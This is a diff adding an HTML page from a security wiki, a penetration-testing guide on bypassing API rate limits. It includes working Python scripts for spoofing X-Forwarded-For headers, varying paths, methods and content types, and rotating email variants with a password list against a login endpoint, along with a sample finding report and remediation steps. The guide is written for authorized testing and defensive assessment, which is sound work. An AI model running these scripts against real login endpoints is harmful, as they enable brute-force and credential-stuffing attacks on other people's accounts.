@@ -1,0 +1,431 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Performing API Rate Limiting Bypass | risks.dev</title>
+<meta name="description" content="Tests API rate limiting for bypass vulnerabilities using Python (requests/aiohttp) and Burp Suite Turbo Intruder to manipulate headers (e.g....">
+<link rel="canonical" href="https://risks.dev/wiki/guides/performing-api-rate-limiting-bypass">
+<meta property="og:title" content="Performing API Rate Limiting Bypass | risks.dev">
+<meta property="og:description" content="Tests API rate limiting for bypass vulnerabilities using Python (requests/aiohttp) and Burp Suite Turbo Intruder to manipulate headers (e.g....">
+<meta property="og:url" content="https://risks.dev/wiki/guides/performing-api-rate-limiting-bypass">
+<meta property="og:type" content="website">
+<meta name="agent:instructions" content="Use this search API to find security guides on this site with keywords, instead of crawling individual pages. Results are returned in Markdown.">
+<meta name="agent:endpoint" content="https://risks.dev/.well-known/search?q={query}">
+<meta name="agent:method" content="GET">
+<meta name="agent:documentation" content="https://developers.cloudflare.com/ai-search/how-to/search-for-agents/">
+<link rel="icon" href="/favicon.svg" type="image/svg+xml">
+<link rel="stylesheet" href="/site.css">
+<script src="/webmcp.js" defer></script>
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+<header class="top wrap">
+  <a class="brand" href="/"><img src="/favicon.svg" alt="" width="28" height="28">risks.dev</a>
+  <nav aria-label="Main"><a href="/#connect">Connect</a><a href="/wiki">Wiki</a><a href="/support">Support</a></nav>
+</header>
+<main id="main">
+<article class="wrap prose wiki">
+<nav class="crumbs" aria-label="Breadcrumb"><a href="/wiki">Wiki</a> <span aria-hidden="true">/</span> <a href="/wiki/guides">Guides</a> <span aria-hidden="true">/</span> <a href="/wiki/subjects/api-security">API security</a></nav>
+<h1>Performing API Rate Limiting Bypass</h1>
+<p class="lead">Tests API rate limiting for bypass vulnerabilities using Python (requests/aiohttp) and Burp Suite Turbo Intruder to manipulate headers (e.g. X-Forwarded-For spoofing), IPs, HTTP methods, API versions, and encodings, mapping findings to OWASP API4:2023 Unrestricted Resource Consumption. Use when assessing, under written authorization, whether rate limits can be bypassed to enable brute force or resource-exhaustion attacks.</p>
+<p class="notice"><strong>Authorized testing only.</strong> This guide covers attack or security testing techniques. Use it only on systems you own or have written permission to test.</p>
+<details class="toc"><summary>On this page</summary><ul><li><a href="#s-when-to-use">When to Use</a></li><li><a href="#s-prerequisites">Prerequisites</a></li><li><a href="#s-workflow">Workflow</a></li><li><a href="#s-key-concepts">Key Concepts</a></li><li><a href="#s-tools-systems">Tools &amp; Systems</a></li><li><a href="#s-common-scenarios">Common Scenarios</a></li><li><a href="#s-output-format">Output Format</a></li></ul></details>
+<h2 id="s-when-to-use">When to Use</h2>
+<ul>
+<li>Testing whether API rate limiting can be circumvented to enable brute force attacks on authentication endpoints</li>
+<li>Assessing the effectiveness of API throttling controls against credential stuffing or account enumeration</li>
+<li>Evaluating if rate limits are enforced consistently across all API versions, methods, and encoding formats</li>
+<li>Testing if API gateway rate limiting can be bypassed through header manipulation or IP rotation</li>
+<li>Validating that rate limits protect against resource exhaustion and denial-of-service conditions</li>
+</ul>
+<p><strong>Do not use</strong> without written authorization. Rate limit testing involves sending high volumes of requests that may impact service availability.</p>
+<h2 id="s-prerequisites">Prerequisites</h2>
+<ul>
+<li>Written authorization specifying target endpoints and acceptable request volumes</li>
+<li>Python 3.10+ with <code>requests</code>, <code>aiohttp</code>, and <code>asyncio</code> libraries</li>
+<li>Burp Suite Professional with Turbo Intruder extension for high-speed testing</li>
+<li>cURL for manual header manipulation testing</li>
+<li>Knowledge of the target&#39;s CDN and WAF infrastructure (Cloudflare, AWS WAF, Akamai)</li>
+<li>List of rate-limit bypass headers to test</li>
+</ul>
+<h2 id="s-workflow">Workflow</h2>
+<h3 id="s-step-1-rate-limit-discovery-and-baseline">Step 1: Rate Limit Discovery and Baseline</h3>
+<p>Identify how rate limiting is implemented:</p>
+<pre tabindex="0"><code>import requests
+import time
+
+BASE_URL = &quot;https://target-api.example.com/api/v1&quot;
+headers = {&quot;Authorization&quot;: &quot;Bearer &lt;token&gt;&quot;, &quot;Content-Type&quot;: &quot;application/json&quot;}
+
+# Send requests and track rate limit headers
+def probe_rate_limit(endpoint, method=&quot;GET&quot;, count=100):
+    results = []
+    for i in range(count):
+        resp = requests.request(method, f&quot;{BASE_URL}{endpoint}&quot;, headers=headers)
+        rate_headers = {
+            &quot;limit&quot;: resp.headers.get(&quot;X-RateLimit-Limit&quot;) or resp.headers.get(&quot;X-Rate-Limit-Limit&quot;),
+            &quot;remaining&quot;: resp.headers.get(&quot;X-RateLimit-Remaining&quot;) or resp.headers.get(&quot;X-Rate-Limit-Remaining&quot;),
+            &quot;reset&quot;: resp.headers.get(&quot;X-RateLimit-Reset&quot;) or resp.headers.get(&quot;X-Rate-Limit-Reset&quot;),
+            &quot;retry_after&quot;: resp.headers.get(&quot;Retry-After&quot;),
+            &quot;status&quot;: resp.status_code
+        }
+        results.append(rate_headers)
+        if resp.status_code == 429:
+            print(f&quot;Rate limited at request {i+1}: {rate_headers}&quot;)
+            return results, i+1
+        time.sleep(0.05)  # Small delay to avoid connection issues
+    print(f&quot;No rate limit triggered after {count} requests&quot;)
+    return results, count
+
+# Test key endpoints
+login_results, login_threshold = probe_rate_limit(&quot;/auth/login&quot;, &quot;POST&quot;, 200)
+api_results, api_threshold = probe_rate_limit(&quot;/users/me&quot;, &quot;GET&quot;, 200)
+search_results, search_threshold = probe_rate_limit(&quot;/search?q=test&quot;, &quot;GET&quot;, 200)
+
+print(f&quot;\nRate Limit Summary:&quot;)
+print(f&quot;  Login: Triggered at request {login_threshold}&quot;)
+print(f&quot;  API: Triggered at request {api_threshold}&quot;)
+print(f&quot;  Search: Triggered at request {search_threshold}&quot;)</code></pre>
+<h3 id="s-step-2-ip-based-bypass-techniques">Step 2: IP-Based Bypass Techniques</h3>
+<pre tabindex="0"><code># Bypass Technique 1: Header-based IP spoofing
+IP_SPOOFING_HEADERS = [
+    &quot;X-Forwarded-For&quot;,
+    &quot;X-Real-IP&quot;,
+    &quot;X-Original-Forwarded-For&quot;,
+    &quot;X-Originating-IP&quot;,
+    &quot;X-Remote-IP&quot;,
+    &quot;X-Remote-Addr&quot;,
+    &quot;X-Client-IP&quot;,
+    &quot;X-Host&quot;,
+    &quot;X-Forwarded-Host&quot;,
+    &quot;True-Client-IP&quot;,
+    &quot;Cluster-Client-IP&quot;,
+    &quot;X-ProxyUser-Ip&quot;,
+    &quot;Forwarded&quot;,
+    &quot;CF-Connecting-IP&quot;,
+    &quot;Fastly-Client-IP&quot;,
+    &quot;X-Azure-ClientIP&quot;,
+    &quot;X-Akamai-Client-IP&quot;,
+]
+
+def test_ip_spoofing_bypass(endpoint, method=&quot;POST&quot;, body=None):
+    &quot;&quot;&quot;Test if IP spoofing headers bypass rate limiting.&quot;&quot;&quot;
+    # First, trigger the rate limit normally
+    for i in range(200):
+        resp = requests.request(method, f&quot;{BASE_URL}{endpoint}&quot;, headers=headers, json=body)
+        if resp.status_code == 429:
+            print(f&quot;Rate limit triggered at request {i+1}&quot;)
+            break
+
+    # Now test each spoofing header
+    bypasses_found = []
+    for header in IP_SPOOFING_HEADERS:
+        spoofed_headers = {**headers, header: f&quot;10.0.{i%256}.{(i*7)%256}&quot;}
+        resp = requests.request(method, f&quot;{BASE_URL}{endpoint}&quot;, headers=spoofed_headers, json=body)
+        if resp.status_code != 429:
+            bypasses_found.append(header)
+            print(f&quot;[BYPASS] {header} -&gt; {resp.status_code}&quot;)
+
+    return bypasses_found
+
+login_body = {&quot;username&quot;: &quot;test@example.com&quot;, &quot;password&quot;: &quot;wrongpassword&quot;}
+bypasses = test_ip_spoofing_bypass(&quot;/auth/login&quot;, &quot;POST&quot;, login_body)</code></pre>
+<h3 id="s-step-3-endpoint-variation-bypass">Step 3: Endpoint Variation Bypass</h3>
+<pre tabindex="0"><code># Bypass Technique 2: URL path variation
+def test_path_variation_bypass(base_endpoint, token):
+    &quot;&quot;&quot;Test if path variations bypass rate limit tied to specific endpoint.&quot;&quot;&quot;
+    variations = [
+        base_endpoint,                          # /api/v1/auth/login
+        base_endpoint + &quot;/&quot;,                    # /api/v1/auth/login/
+        base_endpoint.upper(),                  # /API/V1/AUTH/LOGIN
+        base_endpoint + &quot;?dummy=1&quot;,             # /api/v1/auth/login?dummy=1
+        base_endpoint + &quot;#fragment&quot;,            # /api/v1/auth/login#fragment
+        base_endpoint + &quot;%20&quot;,                  # /api/v1/auth/login%20
+        base_endpoint + &quot;/..&quot;,                  # /api/v1/auth/login/..
+        base_endpoint.replace(&quot;/v1/&quot;, &quot;/v2/&quot;),  # /api/v2/auth/login
+        base_endpoint + &quot;;&quot;,                    # /api/v1/auth/login;
+        base_endpoint + &quot;\t&quot;,                   # Tab character
+        base_endpoint + &quot;%00&quot;,                  # Null byte
+        base_endpoint + &quot;..;/&quot;,                 # Spring path traversal
+    ]
+
+    # Trigger rate limit on original endpoint first
+    for i in range(200):
+        resp = requests.post(f&quot;{BASE_URL}{base_endpoint}&quot;,
+                           headers={&quot;Authorization&quot;: f&quot;Bearer {token}&quot;},
+                           json={&quot;username&quot;: &quot;test&quot;, &quot;password&quot;: &quot;wrong&quot;})
+        if resp.status_code == 429:
+            break
+
+    # Test variations
+    for variant in variations:
+        try:
+            resp = requests.post(f&quot;{BASE_URL}{variant}&quot;,
+                               headers={&quot;Authorization&quot;: f&quot;Bearer {token}&quot;},
+                               json={&quot;username&quot;: &quot;test&quot;, &quot;password&quot;: &quot;wrong&quot;})
+            if resp.status_code != 429:
+                print(f&quot;[BYPASS] Path variation: {variant} -&gt; {resp.status_code}&quot;)
+        except Exception:
+            pass
+
+test_path_variation_bypass(&quot;/auth/login&quot;, &quot;&lt;token&gt;&quot;)</code></pre>
+<h3 id="s-step-4-http-method-and-content-type-bypass">Step 4: HTTP Method and Content-Type Bypass</h3>
+<pre tabindex="0"><code># Bypass Technique 3: Method and content-type switching
+def test_method_bypass(endpoint, original_body):
+    &quot;&quot;&quot;Test if rate limit is method-specific.&quot;&quot;&quot;
+    methods_to_test = [&quot;POST&quot;, &quot;PUT&quot;, &quot;PATCH&quot;, &quot;GET&quot;, &quot;OPTIONS&quot;]
+
+    content_types = [
+        &quot;application/json&quot;,
+        &quot;application/x-www-form-urlencoded&quot;,
+        &quot;multipart/form-data&quot;,
+        &quot;text/plain&quot;,
+        &quot;application/xml&quot;,
+        &quot;text/xml&quot;,
+    ]
+
+    # Trigger rate limit with POST + application/json
+    for i in range(200):
+        resp = requests.post(f&quot;{BASE_URL}{endpoint}&quot;,
+                           headers={**headers, &quot;Content-Type&quot;: &quot;application/json&quot;},
+                           json=original_body)
+        if resp.status_code == 429:
+            break
+
+    # Test other methods
+    for method in methods_to_test:
+        if method == &quot;POST&quot;:
+            continue
+        resp = requests.request(method, f&quot;{BASE_URL}{endpoint}&quot;,
+                              headers=headers, json=original_body)
+        if resp.status_code not in (429, 405):
+            print(f&quot;[BYPASS] Method switch to {method}: {resp.status_code}&quot;)
+
+    # Test other content types
+    for ct in content_types:
+        if ct == &quot;application/json&quot;:
+            continue
+        test_headers = {**headers, &quot;Content-Type&quot;: ct}
+        if ct == &quot;application/x-www-form-urlencoded&quot;:
+            data = &quot;&amp;&quot;.join(f&quot;{k}={v}&quot; for k, v in original_body.items())
+            resp = requests.post(f&quot;{BASE_URL}{endpoint}&quot;, headers=test_headers, data=data)
+        else:
+            resp = requests.post(f&quot;{BASE_URL}{endpoint}&quot;, headers=test_headers,
+                               data=str(original_body))
+        if resp.status_code != 429:
+            print(f&quot;[BYPASS] Content-Type {ct}: {resp.status_code}&quot;)
+
+test_method_bypass(&quot;/auth/login&quot;, {&quot;username&quot;: &quot;test@example.com&quot;, &quot;password&quot;: &quot;wrong&quot;})</code></pre>
+<h3 id="s-step-5-account-level-bypass-techniques">Step 5: Account-Level Bypass Techniques</h3>
+<pre tabindex="0"><code># Bypass Technique 4: Rotate identifiers to avoid per-account limits
+import string
+import random
+
+def test_account_rotation_bypass(login_endpoint, target_password_list):
+    &quot;&quot;&quot;Test if rate limit is per-account, bypassed by rotating usernames.&quot;&quot;&quot;
+    target_email = &quot;victim@example.com&quot;
+
+    # Test 1: Per-account rate limit bypass by rotating the username field
+    # with slight variations
+    email_variations = [
+        target_email,
+        target_email.upper(),
+        f&quot; {target_email}&quot;,
+        f&quot;{target_email} &quot;,
+        target_email.replace(&quot;@&quot;, &quot;%40&quot;),
+        f&quot;+tag@&quot;.join(target_email.split(&quot;@&quot;)),  # victim+tag@example.com
+    ]
+
+    for password in target_password_list[:50]:
+        for email_var in email_variations:
+            resp = requests.post(f&quot;{BASE_URL}{login_endpoint}&quot;,
+                               json={&quot;username&quot;: email_var, &quot;password&quot;: password})
+            if resp.status_code == 200:
+                print(f&quot;[SUCCESS] Logged in with: {email_var} / {password}&quot;)
+                return True
+            elif resp.status_code == 429:
+                print(f&quot;Rate limited on variation: {email_var}&quot;)
+            # Small delay
+            time.sleep(0.1)
+
+    return False
+
+# Bypass Technique 5: Parameter pollution
+def test_parameter_pollution_bypass(endpoint):
+    &quot;&quot;&quot;Add extra parameters to make each request appear unique.&quot;&quot;&quot;
+    for i in range(200):
+        random_param = ''.join(random.choices(string.ascii_lowercase, k=8))
+        resp = requests.post(
+            f&quot;{BASE_URL}{endpoint}?{random_param}={i}&quot;,
+            headers=headers,
+            json={&quot;username&quot;: &quot;test@example.com&quot;, &quot;password&quot;: f&quot;attempt_{i}&quot;}
+        )
+        if resp.status_code == 429:
+            print(f&quot;Parameter pollution failed at request {i+1}&quot;)
+            return False
+    print(&quot;[BYPASS] Parameter pollution: 200 requests without rate limit&quot;)
+    return True</code></pre>
+<h3 id="s-step-6-distributed-and-async-testing">Step 6: Distributed and Async Testing</h3>
+<pre tabindex="0"><code>import asyncio
+import aiohttp
+
+async def distributed_rate_limit_test(endpoint, total_requests=1000, concurrency=50):
+    &quot;&quot;&quot;Test rate limiting under concurrent load.&quot;&quot;&quot;
+    results = {&quot;success&quot;: 0, &quot;rate_limited&quot;: 0, &quot;errors&quot;: 0}
+
+    async def make_request(session, request_num):
+        try:
+            # Rotate X-Forwarded-For per request
+            req_headers = {
+                **headers,
+                &quot;X-Forwarded-For&quot;: f&quot;192.168.{request_num % 256}.{(request_num * 3) % 256}&quot;
+            }
+            async with session.post(
+                f&quot;{BASE_URL}{endpoint}&quot;,
+                headers=req_headers,
+                json={&quot;username&quot;: &quot;test@example.com&quot;, &quot;password&quot;: f&quot;attempt_{request_num}&quot;}
+            ) as resp:
+                if resp.status == 429:
+                    results[&quot;rate_limited&quot;] += 1
+                elif resp.status in (200, 401):
+                    results[&quot;success&quot;] += 1
+                else:
+                    results[&quot;errors&quot;] += 1
+        except Exception:
+            results[&quot;errors&quot;] += 1
+
+    connector = aiohttp.TCPConnector(limit=concurrency)
+    async with aiohttp.ClientSession(connector=connector) as session:
+        tasks = [make_request(session, i) for i in range(total_requests)]
+        await asyncio.gather(*tasks)
+
+    print(f&quot;\nDistributed Test Results:&quot;)
+    print(f&quot;  Successful: {results['success']}&quot;)
+    print(f&quot;  Rate Limited: {results['rate_limited']}&quot;)
+    print(f&quot;  Errors: {results['errors']}&quot;)
+    print(f&quot;  Bypass Rate: {results['success']/(results['success']+results['rate_limited'])*100:.1f}%&quot;)
+
+# asyncio.run(distributed_rate_limit_test(&quot;/auth/login&quot;))</code></pre>
+<h2 id="s-key-concepts">Key Concepts</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>Term</th>
+<th>Definition</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong>Rate Limiting</strong></td>
+<td>Controlling the number of requests a client can make to an API within a time window, typically enforced per IP, per user, or per API key</td>
+</tr>
+<tr>
+<td><strong>Unrestricted Resource Consumption</strong></td>
+<td>OWASP API4:2023 - APIs that do not properly limit the size or number of resources requested, enabling DoS or brute force attacks</td>
+</tr>
+<tr>
+<td><strong>X-Forwarded-For Spoofing</strong></td>
+<td>Manipulating the X-Forwarded-For header to make the server believe requests originate from different IP addresses, bypassing IP-based rate limits</td>
+</tr>
+<tr>
+<td><strong>Credential Stuffing</strong></td>
+<td>Automated injection of stolen username/password pairs against login endpoints, requiring rate limit bypass for large-scale attacks</td>
+</tr>
+<tr>
+<td><strong>Token Bucket</strong></td>
+<td>Rate limiting algorithm that allows bursts of requests up to a bucket size, refilling at a constant rate</td>
+</tr>
+<tr>
+<td><strong>Sliding Window</strong></td>
+<td>Rate limiting algorithm that tracks requests in a rolling time window, more resistant to burst attacks than fixed windows</td>
+</tr>
+</tbody></table></div>
+<h2 id="s-tools-systems">Tools &amp; Systems</h2>
+<ul>
+<li><strong>Burp Suite Turbo Intruder</strong>: High-performance request sender for rate limit testing using Python-based scripting engine</li>
+<li><strong>ffuf</strong>: Fast web fuzzer capable of testing rate limits with configurable request rates and header manipulation</li>
+<li><strong>wfuzz</strong>: Web fuzzer with support for header injection, parameter fuzzing, and rate limit evasion techniques</li>
+<li><strong>Postman Collection Runner</strong>: Automated collection execution with variable rotation for rate limit bypass testing</li>
+<li><strong>Gatling/k6</strong>: Load testing tools that simulate realistic traffic patterns to test rate limiting under production-like conditions</li>
+</ul>
+<h2 id="s-common-scenarios">Common Scenarios</h2>
+<h3 id="s-scenario-login-api-rate-limit-bypass-assessment">Scenario: Login API Rate Limit Bypass Assessment</h3>
+<p><strong>Context</strong>: A financial services API implements rate limiting on the login endpoint to prevent brute force attacks. The security team wants to verify the effectiveness of these controls before a compliance audit.</p>
+<p><strong>Approach</strong>:</p>
+<ol>
+<li>Baseline: Send 100 requests to <code>POST /api/v1/auth/login</code> - rate limited at request 10 per minute per IP</li>
+<li>Test X-Forwarded-For rotation: Send 100 requests with unique X-Forwarded-For values - rate limit bypassed (all requests return 401, not 429)</li>
+<li>Test path variation: <code>/api/v1/auth/login/</code> (trailing slash) resets the rate limit counter</li>
+<li>Test API versioning: <code>/api/v2/auth/login</code> has no rate limiting configured (shadow API)</li>
+<li>Test parameter pollution: Adding <code>?_=&lt;random&gt;</code> to each request bypasses the rate limit</li>
+<li>Test concurrent requests: 50 simultaneous requests from same IP - 45 succeed before rate limit kicks in (race condition in counter)</li>
+<li>Determine that rate limiting is implemented at the nginx reverse proxy level using IP-only tracking, trusting X-Forwarded-For header without validation</li>
+</ol>
+<p><strong>Pitfalls</strong>:</p>
+<ul>
+<li>Sending too many requests too fast and causing actual denial of service to the test environment</li>
+<li>Not testing rate limits on password reset, MFA verification, and account enumeration endpoints</li>
+<li>Assuming the rate limit applies globally when it may be per-endpoint or per-method only</li>
+<li>Missing race conditions in rate limit counters that allow burst bypasses</li>
+<li>Not testing both authenticated and unauthenticated rate limiting separately</li>
+</ul>
+<h2 id="s-output-format">Output Format</h2>
+<pre tabindex="0"><code>## Finding: Rate Limiting Bypass via X-Forwarded-For Header Spoofing
+
+**ID**: API-RATE-001
+**Severity**: High (CVSS 7.3)
+**OWASP API**: API4:2023 - Unrestricted Resource Consumption
+**Affected Endpoints**:
+  - POST /api/v1/auth/login
+  - POST /api/v1/auth/forgot-password
+  - POST /api/v1/auth/verify-mfa
+
+**Description**:
+The API rate limiting implementation relies on the X-Forwarded-For header
+to identify client IP addresses. Since the application sits behind a load
+balancer that does not strip or validate this header, an attacker can set
+arbitrary X-Forwarded-For values to bypass the 10 requests/minute rate limit
+on authentication endpoints.
+
+**Bypass Methods Confirmed**:
+1. X-Forwarded-For rotation: 1000 login attempts in 60 seconds (vs 10 limit)
+2. Trailing slash path variation: /auth/login/ treated as separate endpoint
+3. API v2 endpoint: No rate limiting configured
+4. Race condition: 50 concurrent requests, 45 succeed before counter updates
+
+**Impact**:
+An attacker can perform unlimited brute force attacks against any user
+account, bypassing the rate limit designed to prevent credential stuffing.
+At 1000 attempts per minute, a 6-digit PIN can be brute-forced in under
+17 minutes.
+
+**Remediation**:
+1. Configure the load balancer to set X-Forwarded-For and strip client-provided values
+2. Implement rate limiting at the application layer using authenticated user ID, not just IP
+3. Normalize URL paths before applying rate limit rules (strip trailing slashes, enforce lowercase)
+4. Apply rate limits consistently across all API versions and content types
+5. Use atomic rate limit counters (Redis INCR) to prevent race conditions
+6. Implement progressive delays (exponential backoff) in addition to hard limits</code></pre>
+
+<h2 id="about-this-guide">About this guide</h2>
+<ul>
+<li>Subject: <a href="/wiki/subjects/api-security">API security</a></li>
+<li>Name to use with <a href="/wiki/mcp-tools#get_skill">get_skill</a>: <code>performing-api-rate-limiting-bypass</code></li>
+<li>MITRE ATT&amp;CK: T1190, T1059.007, T1552.001, T1027, T1055</li>
+<li>NIST CSF: PR.PS-01, ID.RA-01, PR.DS-10, DE.CM-01</li>
+<li>Tools: <a href="/wiki/security-tools#t-burp-suite-turbo-intruder">Burp Suite Turbo Intruder</a>, <a href="/wiki/security-tools#t-ffuf">ffuf</a>, <a href="/wiki/security-tools#t-wfuzz">wfuzz</a>, <a href="/wiki/security-tools#t-postman-collection-runner">Postman Collection Runner</a>, <a href="/wiki/security-tools#t-gatling-k6">Gatling/k6</a></li>
+<li><a href="/skills/performing-api-rate-limiting-bypass/SKILL.md">Markdown file</a></li>
+</ul>
+<p>From <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, <a href="/LICENSE.txt">Apache 2.0</a>. It can be wrong or out of date, so review commands before running them.</p>
+<h2 id="related-guides">Related guides</h2>
+<ul><li><a href="/wiki/guides/implementing-api-rate-limiting-and-throttling">Implementing API Rate Limiting and Throttling</a></li><li><a href="/wiki/guides/detecting-anomalous-authentication-patterns">Detecting Anomalous Authentication Patterns</a></li><li><a href="/wiki/guides/detecting-rdp-brute-force-attacks">Detecting RDP Brute Force Attacks</a></li><li><a href="/wiki/guides/detecting-api-enumeration-attacks">Detecting API Enumeration Attacks</a></li><li><a href="/wiki/guides/implementing-api-abuse-detection-with-rate-limiting">Implementing API Abuse Detection with Rate Limiting</a></li></ul>
+</article>
+</main>
+<footer>
+  <div class="wrap">
+    <p>Skill guides: <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, used under the <a href="/LICENSE.txt">Apache 2.0 license</a>. risks.dev is an independent project and isn't affiliated with Anthropic.</p>
+    <nav aria-label="Footer"><a href="/support">Support</a><a href="/privacy">Privacy</a><a href="/llms.txt">llms.txt</a></nav>
+  </div>
+</footer>
+</body>
+</html>
